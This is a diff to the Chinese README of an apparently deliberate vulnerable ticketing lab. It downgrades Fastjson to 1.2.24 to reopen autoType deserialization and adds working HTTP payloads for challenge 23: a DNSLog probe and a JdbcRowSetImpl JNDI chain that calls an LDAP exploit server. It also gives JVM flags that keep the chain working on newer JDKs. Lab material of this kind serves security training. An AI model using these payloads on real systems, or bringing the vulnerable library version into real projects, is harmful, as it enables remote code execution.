@@ -15,20 +15,20 @@
 
 | 组件 | 版本 / 说明 |
 |---|---|
-| JDK | 11（`pom.xml` 中 `java.version=11`，可使用 JDK 11/17 运行） |
+| JDK | **必须为 11**（`pom.xml` 中 `java.version=11`）。靶场仅在 JDK 11 下验证通过，请勿使用 JDK 17/21，原因见下方说明 |
 | Spring Boot | 2.7.18 |
 | Spring Security | 随 Boot 2.7（`permitAll` 放行，实际鉴权由 Sa-Token 完成） |
 | MyBatis-Plus | 3.5.5 |
 | Sa-Token | 1.37.0（`sa-token-spring-boot-starter`） |
 | SpringDoc OpenAPI | 1.7.0（Swagger 3，`springdoc-openapi-ui`） |
-| Fastjson | 1.2.83（用于 API10 演示） |
+| Fastjson | 1.2.24（autoType 默认开启，用于 API10 演示） |
 | 连接池 | HikariCP（随 Boot 默认版本，`maximum-pool-size: 20`） |
 | 数据库 | MySQL 5.7 |
 | 构建工具 | Maven |
 | 定时任务 | `@EnableScheduling` 已启用，当前未注册具体定时任务 |
 | 前端 | 原生 HTML + Bootstrap 5.3.0 + Chart.js 4.4.8，静态资源内置于 `static` 目录 |
 
-> 注：旧版 README 中记载的 “Spring Boot 3.x / JDK 21” 为早期规划描述；当前工程实际为 Spring Boot 2.7.18 + JDK 11（与 `jumai_code_audit_report.md` 一致）。
+> 关于 JDK 版本：早期 README 曾记载 “Spring Boot 3.x / JDK 21”，后续又一度允许 “JDK 11/17”，均不再适用。当前工程固定为 **Spring Boot 2.7.18 + JDK 11**，且**必须使用 JDK 11 运行**：靶场的 Fastjson 1.2.24 `autoType` 演示依赖 `com.sun.rowset.JdbcRowSetImpl` 等 JDK 内部类，JDK 9+ 的模块系统在 17/21 上默认禁止反射访问这些包，会直接抛出 `InaccessibleObjectException`，挑战 23 无法复现（详见“十、已知问题与说明”第 4 条）。
 
 ---
 
@@ -60,6 +60,11 @@ jumai/
 
 ## 三、快速启动
 
+0. **准备 JDK 11（强制）**：确认 `JAVA_HOME` 与 IDE 的 Project SDK、Module SDK 均指向 JDK 11，且 Language Level 不低于 11。不要在 JDK 17/21 下运行——Fastjson 1.2.24 的 autoType 利用链会被模块系统阻断，挑战 23 无法复现。
+   ```
+   java -version        # 应输出 11.x
+   mvn -v               # 应显示 Java version: 11.x
+   ```
 1. **准备数据库**：启动本地 MySQL 5.7，确保账号 `root/root` 可连接。首次运行需先创建空库（应用启动即建立连接池，库不存在会直接启动失败）：
    ```sql
    CREATE DATABASE IF NOT EXISTS jumai_ticket DEFAULT CHARACTER SET utf8mb4;
@@ -74,11 +79,11 @@ jumai/
    mvn clean package -DskipTests
    java -jar target/jumai-ticket-0.0.1-SNAPSHOT.jar
    ```
-3. **初始化 / 重置数据**（可重复执行，一键恢复到初始状态）：
+3. **初始化 / 重置数据**（可重复执行，一键恢复到初始状态，**只能手动触发**）：
    ```
    http://localhost:8081/api/system/init-db
    ```
-   应用启动时还会自动检查并补齐 `orders.pay_time` 字段（`/api/system/fix-orders-pay-time` 可手动触发）。
+   应用启动时**不再**自动执行 `init.sql`，也不会自动补齐数据，重启不会影响已有用户、订单等业务数据；首次部署后请访问一次上述地址完成建表与初始数据导入。启动阶段仅做两项只读检查：确认数据库存在、确认 `orders.pay_time` 字段存在（后者也可用 `/api/system/fix-orders-pay-time` 手动触发）。
 4. **访问入口**：
 
 | 入口 | 地址 |
@@ -100,7 +105,7 @@ jumai/
 |---|---|---|---|---|
 | `admin` | `admin123` | admin | 999999.99 | 管理后台 |
 | `user1` | `123456` | user | 1000.00 | 普通用户（已填身份证与地址，可下单） |
-| `user2` | `654321` | user | 500.00 | 普通用户 |
+| `user2` | `123456` | user | 500.00 | 普通用户 |
 
 登录接口返回体中直接携带 Token，同时写入 `satoken` Cookie；前端后续请求通过 `satoken` 请求头携带。
 
@@ -421,16 +426,32 @@ satoken: <user1 的 Token>
 
 - **漏洞点**：`POST /api/logistics/update`
 - **描述**：模拟接收第三方物流回调时，将请求体字符串直接交给 Fastjson `JSON.parse` 解析，未限制类型、未做白名单或签名校验。攻击者控制“第三方系统”即可投递恶意序列化载荷。
-- **状态**：已植入（部分可利用）。Fastjson 1.2.83 默认关闭 autoType，`@type` 载荷会返回 `autoType is not support`，可作为不安全反序列化行为的验证点；直接 RCE 受版本默认策略阻断。正常业务 JSON 可成功处理。
+- **状态**：已植入（可完整利用，**需 JDK 11**）。`pom.xml` 中 Fastjson 版本为 `1.2.24`，该版本默认开启 autoType 且无白名单校验，`@type` 会被直接实例化：
+  1. 探测级：`java.net.InetAddress` 载荷触发 DNS 请求，可在 DNSLog 平台看到回连记录；
+  2. 完整链：`com.sun.rowset.JdbcRowSetImpl` + `dataSourceName` 触发 JNDI lookup，配合 LDAP/RMI 恶意服务实现 RCE。该链路依赖 `com.sun.rowset` 的可反射访问，在 JDK 17/21 上会被模块系统拦截（`InaccessibleObjectException`），因此靶场固定使用 JDK 11。
 - **Payload**：
+
+探测级（DNSLog）：
 
 ```http
 POST /api/logistics/update HTTP/1.1
 Content-Type: application/json
 satoken: <user1 的 Token>
 
-"{\"@type\":\"java.net.InetAddress\",\"val\":\"dnslog.example.com\"}"
+"{\"@type\":\"java.net.InetAddress\",\"val\":\"your-id.dnslog.cn\"}"
 ```
+
+完整链（JNDI）：
+
+```http
+POST /api/logistics/update HTTP/1.1
+Content-Type: application/json
+satoken: <user1 的 Token>
+
+{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://127.0.0.1:1389/exploit","autoCommit":true}
+```
+
+返回 `更新成功` 或 JNDI 连接异常，均说明 `@type` 已被服务端实际实例化；若返回 `autoType is not support`，说明当前运行的 Fastjson 版本不是 1.2.24，请检查依赖是否被覆盖。
 
 正常对照：
 
@@ -576,13 +597,16 @@ python exploit.py
 1. **注册页为占位实现**：`register.html` 调用 `PUT /api/user/profile`（需登录），页面注册实际不可用；后端已提供 `POST /api/user/register`（需手机验证码），可直接通过接口注册。
 2. **物流标识区分**：`orders.logistics_id` 关联 `logistics.id`（物流内部主键，整数），`orders.waybill_no` 与 `logistics.waybill_no` 为对外运单号（如 `ZT870442606952`）。物流详情接口 `/api/logistics/{logisticsId}` 按内部主键查询；订单详情同时返回内部主键与运单号，前端用内部主键请求物流详情，运单号仅作展示，不再以订单号或运单号直接查询物流。
 3. **接口鉴权口径**：`/api/ticket/list`、`/api/ticket/comments/**`、`/api/verify-code/view`、`/api/system/init-db` 等为匿名可访问；其余 `/api/**` 均需登录，但多数未做角色与对象归属校验（即上述漏洞来源）。
-4. **依赖与版本**：Fastjson 1.2.83、Spring Boot 2.7.18 均为演示选型，不具备生产安全性。
-5. **存量数据**：`init.sql` 的图片地址已改为相对路径，但已初始化过的数据库仍需重新执行 `/api/system/init-db`（或在 `ticket` 表中手工更新 `image_url`）后生效。
+4. **依赖与版本**：Fastjson 1.2.24、Spring Boot 2.7.18 均为演示选型，不具备生产安全性。**运行环境固定为 JDK 11**：Fastjson 1.2.24 的 autoType 利用链需要反射访问 `com.sun.rowset` 等 JDK 内部包，JDK 17/21 的模块系统默认禁止该访问，挑战 23 会以 `InaccessibleObjectException` 失败；如确需在 17/21 上运行，须追加 JVM 参数 `--add-opens java.sql.rowset/com.sun.rowset=ALL-UNNAMED --add-opens java.sql.rowset/javax.sql.rowset=ALL-UNNAMED`，但这不是推荐做法。
+5. **编译期语言级别**：工程源码按 Java 8 兼容语法编写（未使用 `String.isBlank()` 等 9+ 新 API），但 `pom.xml` 的 `java.version` 为 11，请在 IDEA 中把 Project SDK / Module SDK / Language Level 统一设为 11，避免出现"找不到符号"类编译错误。
+6. **存量数据**：`init.sql` 的图片地址已改为相对路径，但已初始化过的数据库仍需重新执行 `/api/system/init-db`（或在 `ticket` 表中手工更新 `image_url`）后生效。
 
 ---
 
 ## 十一、变更记录
 
+- **2026-12-08**：测试账号 `user2` 密码统一为 `123456`（与 `user1` 及 100 个测试用户一致），`challenge.html` 账号表与文档同步更新。
+- **2026-12-07**：运行环境固定为 **JDK 11**。`pom.xml` 中 Fastjson 由 `1.2.83` 降至 `1.2.24`，恢复 autoType 默认开启状态用于挑战 23；同时把源码中的 `String.isBlank()`（Java 11 API）改为 `trim().isEmpty()`，避免 IDE 语言级别为 8 时编译报"找不到符号"。
 - **2026-12-04**：页脚"初始化数据库"右侧新增"下载靶场最新代码"外链（`https://github.com/goldroad/jumai`，新标签页打开）。
 - **2026-12-04**：`/api/system/init-db` 浏览器直接访问时返回初始化结果页，5 秒后自动返回首页（含手动返回链接）；AJAX 携带 `satoken` 调用仍返回纯文本提示。
 - **2026-12-04**：个人中心"我的订单"下方新增"秒杀订单"菜单，展示本人秒杀记录；新增查询接口 `GET /api/ticket/seckill/my`（按当前登录用户过滤，关联演出名称、秒杀价、演出时间与封面）。
